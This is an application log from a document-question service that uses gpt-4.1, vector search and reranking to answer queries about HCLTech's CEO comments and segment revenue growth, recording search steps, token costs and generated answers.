+2026-04-03 09:21:58 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"The CEO comments indicate that HCLTech expects its sectors to maintain or exceed market growth rates through 2028. The company is capitalizing on market trends driven by technological innovation, especially in AI, cloud, data, legacy modernization, and emerging technologies. The CEO outlines 12 key growth vectors as near-term priorities including full-stack AI solutions, vertical digital engineering opportunities (such as in telecommunications, semiconductors, and automotive), and expanding market participation in Focus and New Frontier markets like Germany, France, Japan, Mexico, Brazil, and others. The CEO also emphasizes a strategic shift toward non-linear business models, outcome-based and platform-based services, aiming for revenue growth independent of headcount. HCLTech’s leadership programs, innovation in AI platforms (like AI Force and AI Foundry), and targeted expansion are focused on sustaining growth momentum, enhancing client experience, and solidifying its industry position. The outlook is confident, with technology expected to be a key driver of growth globally and HCLTech making substantial progress across its key growth vectors."}
+2026-04-03 09:21:58 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 09:21:58 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 09:21:58 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0f8765e8-06de-4721-a5e2-b798da51fcb5/token_usage.json
+2026-04-03 09:21:58 - app.services.chatbot - INFO - Extracted metadata for 20 unique sources
+2026-04-03 09:21:58 - app.services.vector_service - INFO - Qdrant vector search took 0.080 seconds
+2026-04-03 09:21:58 - app.services.vector_service - INFO - Vector search found 1 results for query: 'segment growth rates in recent financial results...' (total: 11.691s)
+2026-04-03 09:21:58 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 1 candidates from vector search
+2026-04-03 09:21:58 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (1 < 3)
+2026-04-03 09:21:58 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (1)
+2026-04-03 09:21:58 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 1 results to LLM
+2026-04-03 09:21:58 - app.services.retrieval - INFO - Table search completed in 13.18 seconds
+2026-04-03 09:21:58 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 1 tables
+2026-04-03 09:22:04 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 24339, Output: 210, Total: 24549, Cost: $0.050358
+2026-04-03 09:22:04 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"I couldn't find a detailed segment-wise breakdown of growth rates in the recent consolidated financial results. However, the company reports overall revenue growth and performance trends:\n\n- Revenue growth for the group: Compound Annual Growth Rate (CAGR) of 26.5% over 25 years.\n- Net income growth: CAGR of 22.1% over 25 years.\n- Recent year-over-year consolidated revenue growth: 4.7% in constant currency ($13.8B consolidated revenue).\n- EBIT increased by 4.7%, net income increased by 7.6% in the latest fiscal year.\n\nNo individual segment data is shown, but the company highlights fastest service revenue growth among peers in the last 3 years, indicating strong growth in the IT Services segment. If you need detailed segment growth figures, such as Engineering & R&D vs Products vs Services, they are not included in the context provided."}
+2026-04-03 09:22:04 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 09:22:04 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 09:22:04 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0f8765e8-06de-4721-a5e2-b798da51fcb5/token_usage.json
+2026-04-03 09:22:04 - app.services.chatbot - INFO - Extracted metadata for 20 unique sources
+2026-04-03 09:22:06 - app.services.content_generation - INFO - Content generation completed successfully in 39.41s
+2026-04-03 09:22:06 - app.services.content_generation - INFO - Total tokens used: 226482 input, 2563 output
+2026-04-03 09:22:06 - app.services.content_generation - INFO - Total cost: $0.505656
+2026-04-03 09:22:06 - app.services.content_generation - INFO - Content saved to: /app/results/content-generation/6a7e26c7-332a-4309-b0d4-77e291db2003_20260403_092206_content.md
+2026-04-03 09:22:06 - app.services.content_generation - INFO - Response saved to: /app/results/content-generation/6a7e26c7-332a-4309-b0d4-77e291db2003_20260403_092206_response.json
+2026-04-03 09:22:06 - app.services.content_generation - INFO - ✅ Results saved successfully:
+2026-04-03 09:22:06 - app.services.content_generation - INFO -    📄 Content: /app/results/content-generation/6a7e26c7-332a-4309-b0d4-77e291db2003_20260403_092206_content.md
+2026-04-03 09:22:06 - app.services.content_generation - INFO -    📊 Response: /app/results/content-generation/6a7e26c7-332a-4309-b0d4-77e291db2003_20260403_092206_response.json
+2026-04-03 09:22:06 - app.routers.content_generation - INFO - Content generation completed for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 in 39.41s
+2026-04-03 09:22:06 - app.routers.content_generation - INFO - Generated 3 queries and consulted 3 sources
+2026-04-03 09:22:06 - app.routers.content_generation - INFO - Input tokens: 226482, Output tokens: 2563, Total cost: $0.505656
+2026-04-03 09:22:06 - root - INFO - Response: 200 user_id=medha.ganti@irisbusiness.com processing_time=40.3891s
+2026-04-03 09:22:58 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/content-generation/generate user_id=medha.ganti@irisbusiness.com
+2026-04-03 09:22:58 - app.routers.content_generation - INFO - Received content generation request for document 0f8765e8-06de-4721-a5e2-b798da51fcb5, conversation_id: 6a7e26c7-332a-4309-b0d4-77e291db2003
+2026-04-03 09:22:58 - app.routers.content_generation - INFO - Content request: in short, write how the CEO would say it, about which segments grew the most and which the company is expecting the most from. include the % revenue growth from these segments. take it from the Segmen...
+2026-04-03 09:22:58 - app.routers.content_generation - INFO - Using provided conversation_id: 6a7e26c7-332a-4309-b0d4-77e291db2003
+2026-04-03 09:22:59 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 09:22:59 - app.services.content_generation - INFO - Starting content generation for document 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:23:00 - app.services.content_generation - INFO - Generated 5 search queries via function calling
+2026-04-03 09:23:00 - app.services.content_generation - INFO - Executing 5 queries in parallel (max 5 concurrent)
+2026-04-03 09:23:00 - app.services.content_generation - INFO - Executing query 1: Segment wise breakup of revenue for the latest reporting period
+2026-04-03 09:23:00 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: Segment wise breakup of revenue for the latest reporting period
+2026-04-03 09:23:00 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:23:00 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:23:00 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:23:01 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3799, Output: 38, Total: 3837, Cost: $0.007902
+2026-04-03 09:23:01 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:23:01 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:23:01 - app.services.chatbot - INFO - Function call arguments: {'query': 'segment wise breakup of revenue for the latest reporting period', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:23:01 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'segment wise breakup of revenue for the latest reporting period', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:23:01 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment wise breakup of revenue for the latest reporting period...'
+2026-04-03 09:23:01 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:23:01 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:03 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:03 - app.services.content_generation - INFO - Executing query 2: Revenue growth percentage for each business segment in the latest financial report
+2026-04-03 09:23:03 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: Revenue growth percentage for each business segment in the latest financial report
+2026-04-03 09:23:03 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:23:03 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:23:03 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:23:04 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3801, Output: 40, Total: 3841, Cost: $0.007922
+2026-04-03 09:23:04 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:23:04 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:23:04 - app.services.chatbot - INFO - Function call arguments: {'query': 'Revenue growth percentage for each business segment in the latest financial report', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:23:04 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'Revenue growth percentage for each business segment in the latest financial report', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:23:04 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'Revenue growth percentage for each business segment in the latest financial report...'
+2026-04-03 09:23:04 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:23:04 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:05 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:05 - app.services.content_generation - INFO - Executing query 3: CEO statement on segment performance and expectations
+2026-04-03 09:23:05 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: CEO statement on segment performance and expectations
+2026-04-03 09:23:05 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:23:05 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:23:05 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:23:06 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3796, Output: 68, Total: 3864, Cost: $0.008136
+2026-04-03 09:23:06 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:23:06 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:23:06 - app.services.chatbot - INFO - Function call arguments: {'query': 'CEO statement on segment performance and expectations', 'chunk_types': ['semantic_chunk', 'table_chunk'], 'section_filters': ['Performance Trends', 'Business Highlights', 'Business Outlook', 'Key Growth Vectors', 'Medium-Term Strategic Objectives'], 'data_category': 'consolidated', 'retrieve_priority_tables': False}
+2026-04-03 09:23:06 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'CEO statement on segment performance and expectations', 'chunk_types': ['semantic_chunk', 'table_chunk'], 'section_filters': ['Performance Trends', 'Business Highlights', 'Business Outlook', 'Key Growth Vectors', 'Medium-Term Strategic Objectives'], 'data_category': 'consolidated', 'retrieve_priority_tables': False}
+2026-04-03 09:23:06 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'CEO statement on segment performance and expectations...'
+2026-04-03 09:23:06 - app.services.retrieval - INFO - Applying section filters: ['Performance Trends', 'Business Highlights', 'Business Outlook', 'Key Growth Vectors', 'Medium-Term Strategic Objectives']
+2026-04-03 09:23:07 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:08 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:08 - app.services.content_generation - INFO - Executing query 4: Which segments contributed most to revenue growth according to the Segment wise breakup
+2026-04-03 09:23:08 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: Which segments contributed most to revenue growth according to the Segment wise breakup
+2026-04-03 09:23:08 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:23:08 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:23:08 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:23:09 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3802, Output: 51, Total: 3853, Cost: $0.008012
+2026-04-03 09:23:09 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:23:09 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:23:09 - app.services.chatbot - INFO - Function call arguments: {'query': 'segment-wise revenue growth contribution', 'chunk_types': ['table_chunk', 'semantic_chunk'], 'section_filters': ['Segment wise breakup'], 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:23:09 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'segment-wise revenue growth contribution', 'chunk_types': ['table_chunk', 'semantic_chunk'], 'section_filters': ['Segment wise breakup'], 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:23:09 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment-wise revenue growth contribution...'
+2026-04-03 09:23:09 - app.services.retrieval - INFO - Applying section filters: ['Segment wise breakup']
+2026-04-03 09:23:09 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:11 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:11 - app.services.content_generation - INFO - Executing query 5: CEO comments on future expectations from specific segments
+2026-04-03 09:23:11 - app.services.chatbot - INFO - Processing query for document 0f8765e8-06de-4721-a5e2-b798da51fcb5: CEO comments on future expectations from specific segments
+2026-04-03 09:23:11 - app.services.token_tracker - INFO - Token tracking initialized for document: 0f8765e8-06de-4721-a5e2-b798da51fcb5
+2026-04-03 09:23:11 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:23:11 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:23:12 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 3797, Output: 30, Total: 3827, Cost: $0.007834
+2026-04-03 09:23:12 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:23:12 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:23:12 - app.services.chatbot - INFO - Function call arguments: {'query': 'CEO comments on future expectations from specific segments', 'data_category': 'consolidated'}
+2026-04-03 09:23:12 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'CEO comments on future expectations from specific segments', 'data_category': 'consolidated'}
+2026-04-03 09:23:12 - app.services.retrieval - INFO - Starting semantic search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'CEO comments on future expectations from specific segments...'
+2026-04-03 09:23:12 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:23:12 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Qdrant vector search took 0.224 seconds
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Vector search found 50 results for query: 'CEO statement on segment performance and expectati...' (total: 6.225s)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:23:14 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:23:14 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'CEO statement on segment performance and expectati...'
+2026-04-03 09:23:14 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Qdrant vector search took 0.083 seconds
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Vector search found 50 results for query: 'Revenue growth percentage for each business segmen...' (total: 9.051s)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:23:14 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:23:14 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'Revenue growth percentage for each business segmen...'
+2026-04-03 09:23:14 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Qdrant vector search took 0.077 seconds
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Vector search found 0 results for query: 'segment-wise revenue growth contribution...' (total: 3.581s)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 0 candidates from vector search
+2026-04-03 09:23:14 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (0 < 3)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (0)
+2026-04-03 09:23:14 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 0 results to LLM
+2026-04-03 09:23:14 - app.services.retrieval - INFO - No semantic search results found for query: 'segment-wise revenue growth contribution'
+2026-04-03 09:23:14 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment-wise revenue growth contribution...'
+2026-04-03 09:23:15 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Qdrant vector search took 0.082 seconds
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Vector search found 50 results for query: 'segment wise breakup of revenue for the latest rep...' (total: 13.302s)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:23:16 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:23:16 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'segment wise breakup of revenue for the latest rep...'
+2026-04-03 09:23:16 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Qdrant vector search took 0.082 seconds
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Vector search found 50 results for query: 'CEO comments on future expectations from specific ...' (total: 2.389s)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:23:16 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:23:16 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'CEO comments on future expectations from specific ...'
+2026-04-03 09:23:16 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Qdrant vector search took 0.079 seconds
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Vector search found 1 results for query: 'segment-wise revenue growth contribution...' (total: 0.440s)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 1 candidates from vector search
+2026-04-03 09:23:16 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (1 < 3)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (1)
+2026-04-03 09:23:16 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 1 results to LLM
+2026-04-03 09:23:16 - app.services.retrieval - INFO - Table search completed in 1.98 seconds
+2026-04-03 09:23:16 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 0 sections and 1 tables
+2026-04-03 09:23:18 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 2534, Output: 75, Total: 2609, Cost: $0.005668
+2026-04-03 09:23:18 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"yes","remove_old_context_fully":"no","feedback":"The current context only provides general profit and tax information, not segment-wise revenue details. Search again for a table or section specifically listing segment-wise revenue or growth figures. Try using other relevant keywords such as 'segment revenue', 'segment performance', or 'segment results'.","final_answer":null}
+2026-04-03 09:23:18 - app.services.chatbot - INFO - Evaluate and respond result: continue=yes, remove_old_context_fully=no
+2026-04-03 09:23:18 - app.services.chatbot - INFO - Continuing to iteration 2 with feedback: The current context only provides general profit and tax information, not segment-wise revenue details. Search again for a table or section specifically listing segment-wise revenue or growth figures. Try using other relevant keywords such as 'segment revenue', 'segment performance', or 'segment results'.
+2026-04-03 09:23:18 - app.services.chatbot - INFO - LLM iteration 2
+2026-04-03 09:23:19 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 4477, Output: 104, Total: 4581, Cost: $0.009786
+2026-04-03 09:23:19 - app.services.chatbot - INFO - LLM response (iteration 2): I could not locate a Segment-wise revenue table or section describing which segments contributed most to revenue growth in the "Segment wise breakup" section. The closest result found was a summary table listing profit before tax and tax expense, but it does not provide segment-wise details.
+
+To answer your question, I would need a segment performance table showing revenue growth per segment or a section summarizing contributions by segment. If you have another section title or keyword related to segment revenue, please specify, and I'll search for those details.
+2026-04-03 09:23:19 - app.services.chatbot - INFO - No tool calls, so final answer is the message content
+2026-04-03 09:23:19 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0f8765e8-06de-4721-a5e2-b798da51fcb5/token_usage.json
+2026-04-03 09:23:19 - app.services.chatbot - INFO - Extracted metadata for 1 unique sources
+2026-04-03 09:23:25 - app.services.reranking - INFO - Reranking computation took 9.406 seconds
+2026-04-03 09:23:25 - app.services.reranking - INFO - Reranking completed in 9.406 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:23:25 - app.services.reranking - INFO - Rank improvements: #28→#1, #49→#2, #1→#3
+2026-04-03 09:23:25 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 9.407s)
+2026-04-03 09:23:25 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:23:25 - app.services.retrieval - INFO - Semantic search completed in 13.49 seconds
+2026-04-03 09:23:25 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'CEO comments on future expectations from specific segments...'
+2026-04-03 09:23:26 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:27 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:27 - app.services.reranking - INFO - Reranking computation took 11.186 seconds
+2026-04-03 09:23:27 - app.services.reranking - INFO - Reranking completed in 11.186 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:23:27 - app.services.reranking - INFO - Rank improvements: #13→#1, #28→#2, #27→#3
+2026-04-03 09:23:27 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 11.186s)
+2026-04-03 09:23:27 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:23:27 - app.services.retrieval - INFO - Semantic search completed in 26.18 seconds
+2026-04-03 09:23:27 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'segment wise breakup of revenue for the latest reporting period...'
+2026-04-03 09:23:27 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:29 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:29 - app.services.reranking - INFO - Reranking computation took 14.500 seconds
+2026-04-03 09:23:29 - app.services.reranking - INFO - Reranking completed in 14.500 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:23:29 - app.services.reranking - INFO - Rank improvements: #40→#1, #10→#2, #7→#3
+2026-04-03 09:23:29 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 14.500s)
+2026-04-03 09:23:29 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:23:29 - app.services.retrieval - INFO - Semantic search completed in 22.43 seconds
+2026-04-03 09:23:29 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'CEO statement on segment performance and expectations...'
+2026-04-03 09:23:29 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:30 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:30 - app.services.reranking - INFO - Reranking computation took 15.927 seconds
+2026-04-03 09:23:30 - app.services.reranking - INFO - Reranking completed in 15.927 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:23:30 - app.services.reranking - INFO - Rank improvements: #38→#1, #40→#2, #20→#3
+2026-04-03 09:23:30 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 15.927s)
+2026-04-03 09:23:30 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:23:30 - app.services.retrieval - INFO - Semantic search completed in 26.66 seconds
+2026-04-03 09:23:30 - app.services.retrieval - INFO - Starting table search for document 0f8765e8-06de-4721-a5e2-b798da51fcb5 with query: 'Revenue growth percentage for each business segment in the latest financial report...'
+2026-04-03 09:23:30 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:23:32 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_medha.ganti@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:23:32 - app.services.vector_service - INFO - Qdrant vector search took 0.078 seconds
+2026-04-03 09:23:32 - app.services.vector_service - INFO - Vector search found 1 results for query: 'CEO comments on future expectations from specific ...' (total: 4.771s)
+2026-04-03 09:23:32 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 1 candidates from vector search
+2026-04-03 09:23:32 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (1 < 3)
+2026-04-03 09:23:32 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (1)
+2026-04-03 09:23:32 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 1 results to LLM
+2026-04-03 09:23:32 - app.services.retrieval - INFO - Table search completed in 6.46 seconds
+2026-04-03 09:23:32 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 1 tables
+2026-04-03 09:23:35 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 20266, Output: 163, Total: 20429, Cost: $0.041836
+2026-04-03 09:23:35 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"The CEO's comments on future expectations from specific segments emphasize continued development of offerings in alignment with market trends and evolving client spending patterns. There is a strong commitment to innovation and excellence. Key market growth opportunities identified include Data and AI, enterprise business applications, and cloud services. The IT services market is expected to expand, driven by technological advancements and increased reliance on technology for business objectives. Segments such as AI and GenAI are explicitly highlighted as central to growth and efficiency, unlocking new revenue streams, improving customer experience, and operational efficiency. Differentiated, high-value offerings in key industry verticals are also a focus, supported by upskilling programs in future technologies and deep expertise in engineering and R&D services."}
+2026-04-03 09:23:35 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 09:23:35 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 09:23:35 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0f8765e8-06de-4721-a5e2-b798da51fcb5/token_usage.json
+2026-04-03 09:23:35 - app.services.chatbot - INFO - Extracted metadata for 20 unique sources
+2026-04-03 09:23:35 - app.services.vector_service - INFO - Qdrant vector search took 0.079 seconds
+2026-04-03 09:23:35 - app.services.vector_service - INFO - Vector search found 1 results for query: 'segment wise breakup of revenue for the latest rep...' (total: 5.929s)
+2026-04-03 09:23:35 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 1 candidates from vector search
+2026-04-03 09:23:35 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (1 < 3)
+2026-04-03 09:23:35 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (1)
